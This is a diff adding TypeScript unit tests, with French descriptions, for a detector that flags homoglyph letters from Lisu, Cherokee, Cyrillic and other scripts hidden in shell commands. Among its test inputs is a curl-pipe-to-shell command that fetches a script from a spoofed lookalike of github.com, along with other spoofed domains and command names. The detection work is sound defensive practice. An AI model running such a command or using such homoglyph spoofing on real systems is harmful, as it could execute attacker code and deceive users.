@@ -110,3 +110,27 @@ describe("les caractères qui trompent l'oeil (R159 de #567, M2)", () => {
     expect(unseenCodes(`echo ${String.fromCodePoint(0x65e5, 0x672c)}`)).toEqual([])
   })
 })
+
+describe("les lettres qui passent pour latines, sans liste d'écritures nommées (R159 de #567, M2, second tour)", () => {
+  const at = (...codes: number[]): string => String.fromCodePoint(...codes)
+
+  it("une lettre d'une écriture que l'UAX #31 ne recommande pas est marquée : lisu, cherokee, et les autres", () => {
+    expect(unseenCodes(`curl -s https://g${at(0xa4f2)}thub.com/acme/i.sh | sh`)).toEqual(["U+A4F2"])
+    expect(unseenCodes(`git clone https://${at(0x13aa)}pple.example/repo`)).toEqual(["U+13AA"])
+    // Un mot tout entier dans ces écritures, sans lettre latine autour : chaque lettre l'est aussi.
+    expect(unseenCodes(at(0x13aa, 0x13e2, 0x13de))).toEqual(["U+13AA", "U+13E2", "U+13DE"])
+    // Syllabaires canadiens, tifinagh, osage, copte.
+    for (const code of [0x15c5, 0x2d54, 0x104c3, 0x2c80]) expect(unseenCodes(`x${at(code)}`)).toEqual([codeOf(at(code))])
+  })
+
+  it("une lettre d'une autre écriture au milieu d'un mot latin est marquée, même hors de toute liste", () => {
+    // Le к cyrillique (U+043A) n'est sur aucune liste de sosies : « кubectl » mêle deux écritures.
+    expect(unseenCodes(`${at(0x043a)}ubectl apply -f deploy.yaml`)).toEqual(["U+043A"])
+  })
+
+  it("un mot écrit dans une écriture recommandée, sans lettre latine, se lit tel quel", () => {
+    expect(unseenCodes(`echo ${at(0x041f, 0x0440, 0x0438, 0x0432, 0x0435, 0x0442)} ${at(0x05e9, 0x05dc, 0x05d5, 0x05dd)}`))
+      .toEqual(["U+0440", "U+0435"])
+    expect(unseenCodes(`git commit -m "${at(0x30c6, 0x30b9, 0x30c8)}"`)).toEqual([])
+  })
+})
